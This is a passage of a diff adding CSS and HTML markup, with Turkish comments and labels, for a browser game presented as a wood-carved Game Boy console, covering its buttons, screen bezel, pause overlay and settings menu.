+    background: radial-gradient(circle at 32% 28%, var(--ab-top) 0%, var(--ab-mid) 52%, var(--ab-bot) 100%);
+    color: transparent;
+    font-size: 0;
+    cursor: pointer;
+    box-shadow:
+      0 4px 0 #3a071b,
+      0 6px 10px rgba(0, 0, 0, 0.38),
+      inset 0 2px 3px rgba(255, 210, 225, 0.42),
+      inset 0 -2px 4px rgba(0, 0, 0, 0.45);
+    transition: transform 0.06s, box-shadow 0.06s, filter 0.06s;
+  }
+
+  .ab-btn:active,
+  .ab-btn.pressed {
+    transform: translateY(2px);
+    box-shadow: 0 2px 0 #3a071b, inset 0 2px 4px rgba(0, 0, 0, 0.4);
+    filter: brightness(1.16);
+  }
+
+  .ab-labels-row {
+    display: flex;
+    justify-content: space-around;
+    padding: 7px 8px 0;
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 11px;
+    font-weight: 900;
+    letter-spacing: 1px;
+    color: var(--ink-color);
+  }
+
+  /* GÖMÜLÜ SELECT / START KAUÇUK TUŞLARI */
+  .pill-controls {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 14px;
+    margin-top: 26px;
+    margin-left: -18px;
+  }
+
+  .pill-wrap {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 5px;
+    transform: rotate(-25deg);
+  }
+
+  .pill-well {
+    padding: 3px;
+    border-radius: 999px;
+    background: rgba(0, 0, 0, 0.13);
+    box-shadow: inset 1px 1px 3px rgba(0, 0, 0, 0.24), 0 1px 0 rgba(255, 255, 255, 0.45);
+  }
+
+  .pill-btn {
+    display: block;
+    width: 44px;
+    height: 11px;
+    border-radius: 999px;
+    border: 1px solid rgba(30, 32, 36, 0.55);
+    background: linear-gradient(180deg, #8c8c92 0%, #63646b 65%, #4a4b52 100%);
+    box-shadow: 0 2px 0 #2b2c31, inset 0 1px 1px rgba(255, 255, 255, 0.4);
+    cursor: pointer;
+    transition: transform 0.06s, background 0.06s;
+  }
+
+  .pill-btn:active,
+  .pill-btn.pressed {
+    transform: translateY(1px);
+    box-shadow: 0 1px 0 #2b2c31;
+    background: #8c1d40;
+  }
+
+  .pill-wrap span {
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 8.5px;
+    font-weight: 900;
+    letter-spacing: 1px;
+    color: var(--ink-color);
+  }
+
+  /* ALT KISIM: 🎧 PHONES KABARTMASI + 6'LI HOPARLÖR IZGARASI */
+  .bottom-details {
+    position: relative;
+    height: 54px;
+    margin-top: 10px;
+  }
+
+  .speaker-grille {
+    position: absolute;
+    right: 8px;
+    bottom: 2px;
+    display: flex;
+    gap: 8px;
+    transform: rotate(-28deg);
+  }
+
+  .speaker-slot {
+    width: 6.5px;
+    height: 44px;
+    border-radius: 999px;
+    background: linear-gradient(90deg, #2d2c28 0%, #56544d 58%, #98958a 100%);
+    box-shadow:
+      inset 1.5px 1.5px 3px rgba(0, 0, 0, 0.72),
+      1px 1px 0 rgba(255, 255, 255, 0.45);
+  }
+
+  .phones-mark {
+    position: absolute;
+    left: 50%;
+    bottom: -14px;
+    transform: translateX(-50%);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 3px;
+  }
+
+  .phones-pill {
+    padding: 2px 9px;
+    border-radius: 999px;
+    border: 1px solid rgba(0, 0, 0, 0.14);
+    background: rgba(0, 0, 0, 0.04);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.18), 0 1px 0 rgba(255, 255, 255, 0.48);
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 7.5px;
+    font-weight: 800;
+    letter-spacing: 0.7px;
+    color: rgba(70, 68, 60, 0.62);
+  }
+
+  .phones-notches {
+    display: flex;
+    gap: 3px;
+  }
+
+  .phones-notches i {
+    display: block;
+    width: 2px;
+    height: 7px;
+    background: var(--groove-dark);
+    box-shadow: 1px 0 0 var(--groove-light);
+  }
+
+  /* =========================================================================
+     SİMETRİK USTA İŞİ AHŞAP OYMA GAME BOY TASARIMI (v28 • MATRİS BOYUT EŞİTLEME)
+  ========================================================================= */
+  body.theme-wood-bg {
+    background:
+      radial-gradient(circle at 50% 24%, #2b2118 0%, #16100b 58%, #0a0705 100%);
+  }
+
+  .wood-body-canvas,
+  .wood-shell-svg,
+  .wood-bezel-svg,
+  .brand-wood-secovvv,
+  .wood-speaker-holes {
+    display: none;
+  }
+
+  .console-shell.theme-wood {
+    border-radius: 26px;
+    border: 2px solid #231207;
+    background: linear-gradient(180deg, #875b36 0%, #633e20 50%, #3d2310 100%);
+    box-shadow:
+      0 28px 60px rgba(0, 0, 0, 0.82),
+      0 10px 22px rgba(0, 0, 0, 0.6),
+      inset 0 0 22px rgba(18, 8, 2, 0.78),
+      inset 0 2px 4px rgba(246, 206, 156, 0.34),
+      inset 0 -4px 10px rgba(14, 6, 2, 0.82);
+    padding: 0 22px 20px;
+  }
+
+  .console-shell.theme-wood::before {
+    display: none;
+  }
+
+  .console-shell.theme-wood::after {
+    z-index: 2;
+    background:
+      radial-gradient(ellipse at 50% 0%, rgba(255, 228, 188, 0.16) 0%, transparent 44%),
+      radial-gradient(ellipse at 50% 100%, rgba(12, 5, 1, 0.45) 0%, transparent 48%),
+      linear-gradient(90deg, rgba(16, 7, 2, 0.44) 0%, transparent 9%, transparent 91%, rgba(16, 7, 2, 0.44) 100%);
+  }
+
+  .console-shell.theme-wood .wood-body-canvas {
+    display: block;
+    position: absolute;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    border-radius: inherit;
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .console-shell.theme-wood .wood-shell-svg {
+    display: block;
+    position: absolute;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    pointer-events: none;
+    z-index: 3;
+  }
+
+  .console-shell.theme-wood .shell-inner {
+    z-index: 4;
+  }
+
+  /* ÜST PANEL: Ekran çerçevesiyle birebir hizalı, ahşaba gömülü Aç/Kapa & Rekor yuvaları */
+  .console-shell.theme-wood .top-grooves {
+    margin: 0 0 8px;
+    height: auto;
+    padding: 10px 0 5px;
+    border-bottom: 1.5px solid rgba(18, 8, 2, 0.68);
+    box-shadow: 0 1px 0 rgba(244, 200, 146, 0.24);
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+  }
+
+  .console-shell.theme-wood .top-grooves::before,
+  .console-shell.theme-wood .top-grooves::after {
+    display: none;
+  }
+
+  .console-shell.theme-wood .embossed-power,
+  .console-shell.theme-wood .embossed-record {
+    margin: 0;
+    height: 19px;
+    padding: 0 10px;
+    border-radius: 6px;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    background: linear-gradient(180deg, rgba(18, 8, 3, 0.72) 0%, rgba(38, 19, 8, 0.56) 100%);
+    border: 1px solid rgba(14, 6, 2, 0.82);
+    box-shadow:
+      inset 0 2.5px 5px rgba(0, 0, 0, 0.88),
+      inset 1px 0 3px rgba(0, 0, 0, 0.55),
+      inset 0 -1px 1px rgba(235, 188, 134, 0.14),
+      0 1px 0 rgba(246, 206, 156, 0.34);
+    color: #ecd0a4;
+    font-family: Georgia, 'Times New Roman', serif;
+    font-size: 8.2px;
+    font-weight: 800;
+    letter-spacing: 0.7px;
+    text-shadow: 0 1px 2px rgba(0, 0, 0, 0.92);
+  }
+
+  .console-shell.theme-wood .embossed-record {
+    max-width: 204px;
+  }
+
+  .console-shell.theme-wood .embossed-power:hover {
+    background: linear-gradient(180deg, rgba(28, 13, 5, 0.82) 0%, rgba(52, 26, 11, 0.68) 100%);
+  }
+
+  .console-shell.theme-wood .embossed-power.off-pulse {
+    border-color: rgba(168, 62, 32, 0.62);
+  }
+
+  .console-shell.theme-wood .embossed-power.on {
+    color: #c8f07c;
+    border-color: rgba(110, 160, 48, 0.52);
+    background: linear-gradient(180deg, rgba(22, 36, 10, 0.82) 0%, rgba(36, 56, 16, 0.68) 100%);
+    box-shadow:
+      inset 0 2.5px 5px rgba(0, 0, 0, 0.88),
+      inset 0 0 8px rgba(130, 196, 58, 0.18),
+      0 1px 0 rgba(246, 206, 156, 0.32);
+  }
+
+  /* GÖMME LCD PANEL: Ahşabın içine frezelenmiş derin oyuk yuva (Matris ile birebir yükseklik) */
+  .console-shell.theme-wood .screen-bezel {
+    position: relative;
+    background:
+      linear-gradient(168deg,
+        rgba(18, 8, 3, 0.82) 0%,
+        rgba(38, 19, 8, 0.66) 42%,
+        rgba(56, 30, 13, 0.56) 100%);
+    border-radius: 14px;
+    padding: 12px 20px 13px 12px;
+    border: 1.5px solid rgba(14, 6, 2, 0.86);
+    box-shadow:
+      inset 0 9px 18px rgba(6, 2, 0, 0.92),
+      inset 5px 4px 12px rgba(8, 3, 1, 0.78),
+      inset -3px -3px 8px rgba(232, 184, 128, 0.16),
+      0 -1px 0 rgba(16, 7, 2, 0.72),
+      0 1.5px 0 rgba(246, 206, 156, 0.40),
+      1px 1.5px 0 rgba(246, 206, 156, 0.22);
+  }
+
+  .console-shell.theme-wood .wood-bezel-svg {
+    display: block;
+    position: absolute;
+    inset: 0;
+    width: 100%;
+    height: 100%;
+    pointer-events: none;
+    z-index: 6;
+  }
+
+  .console-shell.theme-wood .bezel-header {
+    display: none;
+  }
+
+  .console-shell.theme-wood .bezel-body {
+    gap: 8px;
+  }
+
+  .console-shell.theme-wood .battery-col {
+    width: 28px;
+    margin-top: -12px;
+  }
+
+  .console-shell.theme-wood .battery-label {
+    font-size: 5.5px;
+    color: #cfa97a;
+    text-shadow: 0 1px 2px rgba(0, 0, 0, 0.95);
+  }
+
+  /* İkinci basamak: LCD camının ahşap yuva içine sıfır oturtulmuş derin kanalı */
+  .console-shell.theme-wood .screen-wrap {
+    background: #341404;
+    border: 3px solid #130702;
+    border-radius: 5px;
+    box-shadow:
+      inset 0 6px 14px rgba(0, 0, 0, 0.88),
+      inset 3px 0 8px rgba(0, 0, 0, 0.62),
+      0 -1px 0 rgba(0, 0, 0, 0.85),
+      0 1px 0 rgba(240, 194, 138, 0.30);
+  }
+
+  .console-shell.theme-wood .screen-wrap::after {
+    background: linear-gradient(
+      128deg,
+      rgba(255, 245, 224, 0.08) 0%,
+      rgba(255, 245, 224, 0.02) 26%,
+      transparent 44%,
+      rgba(0, 0, 0, 0.16) 100%
+    );
+    box-shadow:
+      inset 0 5px 12px rgba(0, 0, 0, 0.52),
+      inset 4px 0 8px rgba(0, 0, 0, 0.36);
+  }
+
+  /* DOĞRUDAN AHŞABA V-KESİM OYULMUŞ SECOVVV YAZISI (KUTU / ETİKET YOK) */
+  .console-shell.theme-wood .brand-row {
+    margin: 8px 0 0;
+    justify-content: center;
+    align-items: center;
+    gap: 10px;
+    width: 100%;
+  }
+
+  .console-shell.theme-wood .brand-nintendo,
+  .console-shell.theme-wood .brand-gameboy,
+  .console-shell.theme-wood .brand-tm {
+    display: none;
+  }
+
+  .console-shell.theme-wood .brand-wood-secovvv {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    width: 100%;
+    padding: 0 2px;
+  }
+
+  .wood-carve-rule {
+    flex: 1;
+    height: 2px;
+    border-radius: 2px;
+    background: linear-gradient(90deg, transparent 0%, rgba(22, 10, 3, 0.72) 22%, rgba(22, 10, 3, 0.72) 100%);
+    box-shadow: 0 1px 0 rgba(244, 202, 148, 0.34);
+  }
+
+  .wood-carve-rule.right {
+    background: linear-gradient(90deg, rgba(22, 10, 3, 0.72) 0%, rgba(22, 10, 3, 0.72) 78%, transparent 100%);
+  }
+
+  .wood-secovvv-svg {
+    display: block;
+    width: 170px;
+    height: 26px;
+    flex-shrink: 0;
+    overflow: visible;
+  }
+
+  /* Kontroller: Simetrik Oyma Ceviz D-Pad & Cilalı Maun A/B Tuşları */
+  .console-shell.theme-wood .controls-area {
+    margin-top: 22px;
+    padding: 0 8px;
+  }
+
+  .console-shell.theme-wood .dpad-well {
+    padding: 10px;
+    border-radius: 50%;
+    background:
+      radial-gradient(circle at 50% 50%,
+        #1c0d05 0%,
+        #321c0c 52%,
+        #523219 68%,
+        #2b1609 80%,
+        transparent 88%);
+    border: 1.5px solid rgba(22, 10, 3, 0.58);
+    box-shadow:
+      inset 0 5px 12px rgba(0, 0, 0, 0.9),
+      inset 0 -2px 4px rgba(240, 194, 140, 0.24),
+      0 1px 0 rgba(240, 194, 140, 0.3);
+  }
+
+  .console-shell.theme-wood .dpad {
+    filter: drop-shadow(0 5px 5px rgba(10, 4, 1, 0.85));
+  }
+
+  .console-shell.theme-wood .dpad button {
+    background:
+      repeating-linear-gradient(
+        90deg,
+        rgba(18, 7, 2, 0.24) 0px,
+        rgba(18, 7, 2, 0.24) 1px,
+        transparent 1px,
+        transparent 4px,
+        rgba(232, 186, 134, 0.12) 4px,
+        rgba(232, 186, 134, 0.12) 5.5px,
+        transparent 5.5px,
+        transparent 9px
+      ),
+      linear-gradient(155deg, #845935 0%, #5c3a1f 50%, #38210f 100%);
+    border: 1px solid rgba(20, 9, 3, 0.65);
+  }
+
+  .console-shell.theme-wood #btnUp {
+    border-radius: 7px 7px 0 0;
+    box-shadow:
+      inset 0 2.5px 3px rgba(246, 204, 154, 0.44),
+      inset 1.5px 0 2px rgba(246, 204, 154, 0.18),
+      inset -1.5px 0 3px rgba(12, 5, 1, 0.7);
+  }
+  .console-shell.theme-wood #btnDown {
+    border-radius: 0 0 7px 7px;
+    box-shadow:
+      inset 0 -3.5px 5px rgba(12, 5, 1, 0.86),
+      inset 1.5px 0 2px rgba(246, 204, 154, 0.16),
+      inset -1.5px 0 3px rgba(12, 5, 1, 0.7);
+  }
+  .console-shell.theme-wood #btnLeft {
+    border-radius: 7px 0 0 7px;
+    box-shadow:
+      inset 2.5px 0 3px rgba(246, 204, 154, 0.38),
+      inset 0 2px 2.5px rgba(246, 204, 154, 0.26),
+      inset 0 -2.5px 3px rgba(12, 5, 1, 0.72);
+  }
+  .console-shell.theme-wood #btnRight {
+    border-radius: 0 7px 7px 0;
+    box-shadow:
+      inset -3px 0 5px rgba(12, 5, 1, 0.84),
+      inset 0 2px 2.5px rgba(246, 204, 154, 0.24),
+      inset 0 -2.5px 3px rgba(12, 5, 1, 0.72);
+  }
+
+  .console-shell.theme-wood .dpad button::after {
+    opacity: 0.45;
+  }
+
+  .console-shell.theme-wood .dpad button:active,
+  .console-shell.theme-wood .dpad button.pressed {
+    background: linear-gradient(155deg, #3e2511 0%, #241307 100%);
+    box-shadow: inset 0 4px 7px rgba(0, 0, 0, 0.94);
+  }
+
+  .console-shell.theme-wood .dpad .center-dot {
+    background:
+      repeating-linear-gradient(
+        90deg,
+        rgba(18, 7, 2, 0.22) 0px,
+        rgba(18, 7, 2, 0.22) 1px,
+        transparent 1px,
+        transparent 4px
+      ),
+      linear-gradient(155deg, #684223 0%, #422712 100%);
+  }
+
+  .console-shell.theme-wood .dpad .center-dot::after {
+    background: radial-gradient(circle at 60% 60%, #6a4425 0%, #241308 100%);
+    box-shadow: inset 0 2.5px 6px rgba(0, 0, 0, 0.92), 0 1px 0 rgba(242, 196, 142, 0.26);
+  }
+
+  /* Temiz Simetrik Oyulmuş Yuvada Cilalı Maun A & B Tuşları */
+  .console-shell.theme-wood .ab-bay-wrap {
+    position: relative;
+    transform: rotate(-24deg);
+    margin-right: 4px;
+    margin-top: 6px;
+  }
+
+  .console-shell.theme-wood .ab-bay {
+    padding: 9px 11px;
+    gap: 17px;
+    border-radius: 999px;
+    background:
+      linear-gradient(180deg, #271106 0%, #3b1c0c 55%, #4e2712 100%);
+    border: 2px solid #220e05;
+    box-shadow:
+      inset 0 5px 12px rgba(0, 0, 0, 0.92),
+      inset 0 -1.5px 4px rgba(242, 194, 140, 0.24),
+      0 1px 0 rgba(242, 196, 142, 0.34);
+  }
+
+  .console-shell.theme-wood .ab-btn {
+    width: 46px;
+    height: 46px;
+    border: 1.5px solid #260b03;
+    background:
+      radial-gradient(ellipse at 32% 22%, rgba(255, 228, 198, 0.52) 0%, rgba(255, 190, 140, 0.14) 24%, transparent 46%),
+      repeating-linear-gradient(
+        118deg,
+        rgba(34, 10, 3, 0.26) 0px,
+        rgba(34, 10, 3, 0.26) 1.2px,
+        transparent 1.2px,
+        transparent 4.2px,
+        rgba(232, 136, 78, 0.18) 4.2px,
+        rgba(232, 136, 78, 0.18) 5.4px,
+        transparent 5.4px,
+        transparent 8.5px
+      ),
+      radial-gradient(circle at 34% 30%, #d46d37 0%, #a03c17 44%, #641e08 82%, #3a0f03 100%);
+    box-shadow:
+      0 5px 0 #2a0b03,
+      0 7px 12px rgba(0, 0, 0, 0.68),
+      inset 0 2.5px 4px rgba(255, 218, 178, 0.56),
+      inset 0 -3.5px 6px rgba(20, 5, 1, 0.72);
+  }
+
+  .console-shell.theme-wood .ab-btn:active,
+  .console-shell.theme-wood .ab-btn.pressed {
+    transform: translateY(3px);
+    box-shadow: 0 2px 0 #2a0b03, inset 0 3px 7px rgba(0, 0, 0, 0.74);
+    filter: brightness(1.08);
+  }
+
+  .console-shell.theme-wood .ab-labels-row {
+    color: #241005;
+    text-shadow: 0 1px 0 rgba(242, 196, 142, 0.45);
+    font-family: Georgia, serif;
+  }
+
+  /* Merkezde Simetrik Oyma Ahşap SELECT & START Tuşları */
+  .console-shell.theme-wood .pill-controls {
+    margin-top: 24px;
+    margin-left: 0;
+    gap: 18px;
+  }
+
+  .console-shell.theme-wood .pill-well {
+    padding: 3px;
+    background: linear-gradient(180deg, #180a03 0%, #2e170a 100%);
+    box-shadow:
+      inset 0 2.5px 5px rgba(0, 0, 0, 0.92),
+      0 1px 0 rgba(242, 196, 142, 0.3);
+  }
+
+  .console-shell.theme-wood .pill-btn {
+    width: 44px;
+    height: 12px;
+    border-radius: 999px;
+    border: 1px solid #1b0b03;
+    background:
+      linear-gradient(180deg, #875c37 0%, #5c3a1e 55%, #341d0c 100%);
+    box-shadow:
+      0 2.5px 0 #170902,
+      0 4px 6px rgba(0, 0, 0, 0.58),
+      inset 0 1.5px 2px rgba(246, 204, 154, 0.44);
+  }
+
+  .console-shell.theme-wood .pill-btn:active,
+  .console-shell.theme-wood .pill-btn.pressed {
+    transform: translateY(1.5px);
+    box-shadow: 0 1px 0 #170902;
+    background: #8c3515;
+  }
+
+  .console-shell.theme-wood .pill-wrap span {
+    color: #241005;
+    text-shadow: 0 1px 0 rgba(242, 196, 142, 0.42);
+    font-family: Georgia, serif;
+    font-size: 8px;
+  }
+
+  /* Alt Kısım: Matris ile birebir aynı yükseklik (54px) */
+  .console-shell.theme-wood .bottom-details {
+    height: 54px;
+    margin-top: 10px;
+  }
+
+  .console-shell.theme-wood .speaker-grille {
+    right: 10px;
+    bottom: 0;
+    transform: none;
+    gap: 0;
+  }
+
+  .console-shell.theme-wood .speaker-slot {
+    display: none;
+  }
+
+  .console-shell.theme-wood .wood-speaker-holes {
+    display: block;
+    width: 78px;
+    height: 54px;
+  }
+
+  .console-shell.theme-wood .phones-mark {
+    bottom: -14px;
+  }
+
+  .console-shell.theme-wood .phones-pill {
+    background: rgba(24, 11, 4, 0.52);
+    border-color: rgba(232, 186, 134, 0.28);
+    color: #e6c699;
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.75), 0 1px 0 rgba(242, 196, 142, 0.24);
+  }
+
+  .console-shell.theme-wood .phones-notches i {
+    background: rgba(22, 10, 3, 0.65);
+    box-shadow: 1px 0 0 rgba(242, 196, 142, 0.24);
+  }
+
+  /* Kenar Ses Kaydırıcıları (Ahşap Uyumlu) */
+  .console-shell.theme-wood .embossed-vol-pill {
+    background: rgba(24, 11, 4, 0.78);
+    border-color: rgba(228, 180, 124, 0.4);
+  }
+
+  .console-shell.theme-wood .vol-sign,
+  .console-shell.theme-wood .vol-pct-badge {
+    color: #f3d5a8;
+  }
+
+  .console-shell.theme-wood .vol-pct-badge {
+    background: #361e0d;
+    border-color: rgba(228, 180, 124, 0.48);
+  }
+
+  .console-shell.theme-wood .vol-fill {
+    background: #dfa962;
+  }
+
+  .console-shell.theme-wood .vol-thumb {
+    border-color: #ecd09e;
+  }
+
+  /* Laptop / kısa ekranlarda Matris.html ile birebir 378x585 boyut eşitlemesi */
+  @media (max-height: 820px) {
+    .console-shell.theme-wood { padding: 0 18px 16px; border-radius: 22px; }
+    .console-shell.theme-wood .top-grooves { margin: 0 0 7px; padding: 9px 0 4px; }
+    .console-shell.theme-wood .embossed-power,
+    .console-shell.theme-wood .embossed-record { height: 18px; font-size: 7.8px; padding: 0 8px; }
+    .console-shell.theme-wood .screen-bezel { padding: 9px 16px 10px 10px; }
+    .console-shell.theme-wood .bezel-body { gap: 6px; }
+    .console-shell.theme-wood .battery-col { width: 24px; }
+    .console-shell.theme-wood .brand-row { margin-top: 6px; }
+    .console-shell.theme-wood .wood-secovvv-svg { width: 146px; height: 22px; }
+    .console-shell.theme-wood .controls-area { margin-top: 15px; }
+    .console-shell.theme-wood .dpad-well { padding: 9px; }
+    .console-shell.theme-wood .ab-btn { width: 41px; height: 41px; }
+    .console-shell.theme-wood .pill-controls { margin-top: 16px; }
+    .console-shell.theme-wood .bottom-details { height: 44px; margin-top: 6px; }
+    .console-shell.theme-wood .wood-speaker-holes { width: 66px; height: 44px; }
+    .console-shell.theme-wood .phones-mark { bottom: -11px; }
+  }
+
+  /* PC KLAVYE REHBERİ */
+  .keys-help {
+    font-size: 11px;
+    color: #b8c2d8;
+    text-align: center;
+    max-width: 640px;
+    line-height: 1.75;
+    background: rgba(255,255,255,0.04);
+    border: 1px solid rgba(255,255,255,0.1);
+    border-radius: 10px;
+    padding: 7px 12px;
+  }
+
+  .keys-help kbd {
+    background: rgba(255,255,255,0.12);
+    border: 1px solid rgba(255,255,255,0.25);
+    border-radius: 4px;
+    padding: 1px 5px;
+    font-family: inherit;
+    font-weight: 700;
+    color: #fff;
+  }
+
+  /* LAPTOP / KISA EKRANLARDA KAYDIRMADAN TAM SIĞMA */
+  @media (max-height: 820px) {
+    body { padding: 6px 10px; gap: 7px; }
+    .console-shell { max-width: 378px; padding: 0 18px 16px; border-radius: 14px 14px 66px 14px; }
+    .top-grooves { margin: 0 -18px 10px; height: 24px; }
+    .screen-bezel { padding: 8px 20px 14px 10px; border-radius: 10px 10px 36px 10px; }
+    .brand-gameboy { font-size: 17px; }
+    .controls-area { margin-top: 18px; }
+    .dpad { grid-template-columns: 30px 30px 30px; grid-template-rows: 30px 30px 30px; }
+    .dpad button, .dpad .center-dot { width: 30px; height: 30px; }
+    .dpad .center-dot::after { width: 18px; height: 18px; }
+    .ab-btn { width: 41px; height: 41px; }
+    .pill-controls { margin-top: 18px; }
+    .bottom-details { height: 44px; margin-top: 6px; }
+    .speaker-slot { width: 5.5px; height: 36px; }
+    .phones-mark { bottom: -11px; }
+    .opt-item { padding: 3px 7px; font-size: 9.5px; }
+    .options-list { gap: 3px; margin-bottom: 5px; }
+    .keys-help { font-size: 10px; padding: 5px 10px; }
+    .side-vol-zone { right: 1px; top: 40px; width: 17px; height: 192px; }
+    .side-vol-zone.left { right: auto; left: 1px; }
+    .embossed-vol-pill { width: 14px; padding: 6px 0; }
+    .vol-pct-badge { right: 19px; font-size: 8.5px; padding: 2px 7px; }
+    .side-vol-zone.left .vol-pct-badge { right: auto; left: 19px; }
+  }
+</style>
+</head>
+<body>
+
+  
+  <div class="console-shell theme-wood" id="consoleShell">
+    
+    <canvas id="woodBodyCanvas" class="wood-body-canvas" width="424" height="700" aria-hidden="true"></canvas>
+
+    
+    <svg class="wood-shell-svg" viewBox="0 0 424 700" preserveAspectRatio="none" aria-hidden="true">
+      <defs>
+        <linearGradient id="carveGold" x1="0" y1="0" x2="1" y2="1">
+          <stop offset="0%" stop-color="#e8be86" stop-opacity="0.56"/>
+          <stop offset="50%" stop-color="#b9854d" stop-opacity="0.28"/>
+          <stop offset="100%" stop-color="#f0ca96" stop-opacity="0.48"/>
+        </linearGradient>
+        <linearGradient id="inlayShadow" x1="0" y1="0" x2="0" y2="1">
+          <stop offset="0%" stop-color="#190b03" stop-opacity="0.78"/>
+          <stop offset="100%" stop-color="#2c1609" stop-opacity="0.52"/>
+        </linearGradient>
+        
+        <g id="carvedCorner">
+          <path d="M 12,42 L 12,20 Q 12,12 20,12 L 42,12" fill="none" stroke="#180a03" stroke-width="2.8" stroke-linecap="round"/>
+          <path d="M 13.4,42 L 13.4,21.4 Q 13.4,13.4 21.4,13.4 L 42,13.4" fill="none" stroke="#e4b77d" stroke-width="1" stroke-linecap="round" opacity="0.5"/>
+          <circle cx="20" cy="20" r="2" fill="#170902"/>
+          <circle cx="19.6" cy="19.6" r="0.95" fill="#d9a86e" opacity="0.6"/>
+        </g>
+      </defs>
+
+      
+      <rect x="8" y="8" width="408" height="684" rx="20" ry="20" fill="none" stroke="#180a03" stroke-width="3" opacity="0.82"/>
+      <rect x="9.5" y="9.5" width="405" height="681" rx="19" ry="19" fill="none" stroke="url(#carveGold)" stroke-width="1.15"/>
+
+      
+      <rect x="14" y="39" width="396" height="647" rx="14" ry="14" fill="none" stroke="url(#inlayShadow)" stroke-width="1.4" opacity="0.75"/>
+      <rect x="15.2" y="40.2" width="393.6" height="644.6" rx="13" ry="13" fill="none" stroke="#ecc28c" stroke-width="0.75" opacity="0.28"/>
+
+      
+      <use href="#carvedCorner" transform="translate(8, 33)"/>
+      <use href="#carvedCorner" transform="translate(416, 33) scale(-1, 1)"/>
+      <use href="#carvedCorner" transform="translate(8, 692) scale(1, -1)"/>
+      <use href="#carvedCorner" transform="translate(416, 692) scale(-1, -1)"/>
+
+      
+      <g stroke-linecap="round">
+        <line x1="20" y1="364" x2="20" y2="584" stroke="#180a03" stroke-width="2" opacity="0.6"/>
+        <line x1="21.3" y1="364" x2="21.3" y2="584" stroke="#e8bc84" stroke-width="0.85" opacity="0.34"/>
+        <line x1="404" y1="364" x2="404" y2="584" stroke="#180a03" stroke-width="2" opacity="0.6"/>
+        <line x1="402.7" y1="364" x2="402.7" y2="584" stroke="#e8bc84" stroke-width="0.85" opacity="0.34"/>
+      </g>
+
+      
+      <g opacity="0.7">
+        <line x1="78" y1="678" x2="174" y2="678" stroke="#180a03" stroke-width="1.5"/>
+        <line x1="78" y1="679.1" x2="174" y2="679.1" stroke="#e8bc84" stroke-width="0.75" opacity="0.42"/>
+        <line x1="250" y1="678" x2="346" y2="678" stroke="#180a03" stroke-width="1.5"/>
+        <line x1="250" y1="679.1" x2="346" y2="679.1" stroke="#e8bc84" stroke-width="0.75" opacity="0.42"/>
+      </g>
+    </svg>
+    <div class="shell-inner">
+
+      
+      <div class="top-grooves">
+        <button type="button" class="embossed-power off-pulse" id="embossedPowerBtn" title="Game Boy'u Aç / Kapat">◄ OFF • ON ►</button>
+        <div class="embossed-record" id="recordPlaque" title="Dünya Tek Oyunculu Rekortmeni (SELECT menüsünden gizlenebilir)">🏆 YÜKLENİYOR...</div>
+      </div>
+
+      
+      <div class="screen-bezel">
+        <svg class="wood-bezel-svg" viewBox="0 0 376 284" preserveAspectRatio="none" aria-hidden="true">
+          
+          <g stroke="#110602" stroke-width="1.3" opacity="0.7">
+            <line x1="2" y1="2" x2="16" y2="16"/>
+            <line x1="374" y1="2" x2="360" y2="16"/>
+            <line x1="2" y1="282" x2="16" y2="268"/>
+            <line x1="374" y1="282" x2="360" y2="268"/>
+          </g>
+          <g stroke="#e4b77d" stroke-width="0.65" opacity="0.24">
+            <line x1="3.2" y1="2" x2="17.2" y2="16"/>
+            <line x1="372.8" y1="2" x2="358.8" y2="16"/>
+            <line x1="3.2" y1="282" x2="17.2" y2="268"/>
+            <line x1="372.8" y1="282" x2="358.8" y2="268"/>
+          </g>
+          
+          <rect x="6" y="6" width="364" height="272" rx="10" ry="10" fill="none" stroke="#110602" stroke-width="1.8" opacity="0.78"/>
+          <rect x="7.3" y="7.3" width="361.4" height="269.4" rx="9" ry="9" fill="none" stroke="#dfa96e" stroke-width="0.75" opacity="0.28"/>
+        </svg>
+        <div class="bezel-header">
+          <div class="bezel-lines"></div>
+          <span>DOT MATRIX WITH STEREO SOUND</span>
+          <div class="bezel-lines right-short"></div>
+        </div>
+
+        <div class="bezel-body">
+          <div class="battery-col">
+            <div class="battery-led off" id="batteryLed"></div>
+            <div class="battery-label">BATTERY</div>
+          </div>
+
+          <div class="screen-wrap">
+            <canvas id="gameCanvas" width="640" height="576"></canvas>
+            <div class="lcd-grid-overlay" id="lcdGridOverlay"></div>
+
+            
+            <div class="overlay hidden" id="overlay">
+              <h1 id="ovTitle">DURAKLATILDI</h1>
+              <div class="subtitle" id="ovSub">DEVAM ETMEK İÇİN START / ENTER / P</div>
+              <div class="overlay-stats" id="ovStats" style="display:none;"></div>
+              <div class="overlay-actions">
+                <button class="start-btn" id="ovPrimaryBtn">DEVAM ET</button>
+                <button class="start-btn secondary" id="ovMenuBtn">ANA MENÜ</button>
+              </div>
+            </div>
+
+            
+            <div class="overlay hidden" id="optionsOverlay">
+
+              
+              <div class="options-view" id="optionsMainView">
+                <h1>AYARLAR</h1>
+                <div class="subtitle">SELECT / ESC İLE KAPAT</div>
+                <div class="options-list" id="optionsList">
+                  <button type="button" class="opt-item selected" data-opt="music">
+                    <span class="opt-left">♪ MÜZİK</span>
+                    <span class="opt-badge" id="optMusicVal">AÇIK</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="sfx">
+                    <span class="opt-left">🔊 EFEKT</span>
+                    <span class="opt-badge" id="optSfxVal">AÇIK</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="ghost">
+                    <span class="opt-left">👻 GÖLGE</span>
+                    <span class="opt-badge" id="optGhostVal">KAPALI</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="lcd">
+                    <span class="opt-left">▦ LCD PİKSEL</span>
+                    <span class="opt-badge" id="optLcdVal">AÇIK</span>
+                  </button>
+                  <button type="button" class="opt-item" data-opt="plaque">
